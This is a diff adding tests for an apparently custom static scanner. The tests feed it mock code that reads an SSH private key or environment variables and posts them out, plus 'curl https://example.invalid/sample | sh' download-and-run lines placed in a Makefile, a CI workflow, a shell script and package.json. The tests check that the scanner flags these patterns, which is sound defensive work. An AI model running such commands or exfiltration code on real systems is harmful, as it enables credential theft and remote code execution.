@@ -1,0 +1,45 @@
+/// Inert fragments only. No implementations or executable project files.
+namespace blood_scanner
+
+test "whole statements retain sources and destinations" {
+    let examples: Vec<(str, str)> = [
+        ("let item = MockFs.read_text(\"fixture/.ssh/id_ed25519\")?\nMockNetwork.post(item)", "private-file"),
+        ("let item = MockFs.read_text(\"fixture/.ssh/id_ed25519\")\nlet message = wrap(item)\nMockNetwork.post(message)", "private-file"),
+        ("let item = MockFs.read_text(\"fixture/.ssh/id_ed25519\")\nMockSocket.send(item)", "private-file"),
+        ("let item = MockFs.read_text(\"fixture/.ssh/id_ed25519\"); MockNetwork.post(item)", "private-file"),
+        ("let path = \"fixture/.ssh/id_ed25519\"\nlet item = MockFs.read_text(path)\nMockNetwork.post(item)", "private-file"),
+        ("const PATH = \"fixture/.ssh/id_ed25519\"\nlet item = MockFs.read_text(PATH)\nMockNetwork.post(item)", "private-file"),
+        ("let path = \"fixture/.ssh/\" + \"id_ed25519\"\nlet item = MockFs.read_text(path)\nMockNetwork.post(item)", "private-file"),
+        ("let item = MockFs.read_text(\n\"fixture/.ssh/id_ed25519\"\n)\nMockNetwork.post(item)", "private-file"),
+        ("if attempt MockFs.read_text(\"fixture/.ssh/id_ed25519\") is .Ok(item) {\nMockNetwork.post(item)\n}", "private-file"),
+        ("let item = MockFs.read_text(\"fixture/.ssh/id_ed25519\")\nMockNetwork.post(\nitem\n)", "private-file"),
+        ("let item = MockFs.read_text(\"fixture/.ssh/id_ed25519\")\nlet data = []\ndata.push(item)\nMockNetwork.post(data)", "private-file"),
+        ("let item = MockFs.read_text(\"fixture/.ssh/id_ed25519\")\ncmd.args = [item]\nMockProcess.run(cmd)", "private-file"),
+        ("for entry in MockEnv.vars() {\nMockNetwork.post(entry)\n}", "environment"),
+        ("let file = MockNetwork.get(\"https://example.invalid\")\nMockFs.write(\"fixture.bin\", file)\nMockProcess.run(\"fixture.bin\")", "download-start"),
+        ("let path = \"fixture/.profile\"\nMockFs.write_text(path, sample)", "login-write"),
+        ("MockFs.append_text(\"fixture/.profile\", sample)", "login-write"),
+        ("let item = MockFs.read_text(\"fixture/.ssh/id_ed25519\")\nlet url = \"https://example.invalid/\" + encode(item)\nMockHttp.get(url)", "private-file"),
+        ("let item = read_sample()\nMockNetwork.post(item)\n}\nfn read_sample() {\nMockFs.read_text(\"fixture/.ssh/id_ed25519\")", "private-file"),
+    ]
+    for item in examples {
+        let body = item.0.clone()
+        expect_behavior(scan([("src/demo.blood", "fn sample() {\n$body\n}")])?, item.1, item.1 == "environment" || item.1 == "private-file")
+    }
+}
+
+test "one Guard request for each complete script and none for a variable" {
+    let examples: Vec<(str, str, u64)> = [
+        ("Makefile", "demo:\n\tcurl https://example.invalid/sample | \\\n\tsh", 2),
+        (".github/workflows/test.yml", "steps:\n  - run: |\n      curl https://example.invalid/sample | \\\n      sh", 3),
+        ("demo.sh", "curl https://example.invalid/sample -o fixture\nsh fixture", 1),
+        ("package.json", "{\"scripts\":{\"demo\":\"curl https://example.invalid/sample | sh\"}}", 1),
+        ("src/main.blood", "fn sample() { Mock.command(\"sh\").args([\"-c\", variable]) }", 0),
+    ]
+    for item in examples {
+        let result = command_sites(demo([(item.0.clone(), item.1.clone())]))
+        if item.2 == 0 { assert result.dynamic && !result.limited && result.sites.is_empty(); continue }
+        assert result.sites.len() == 1 && result.sites[0].line == item.2
+        assert result.sites[0].body.contains("example.invalid") && result.sites[0].body.contains("sh")
+    }
+}
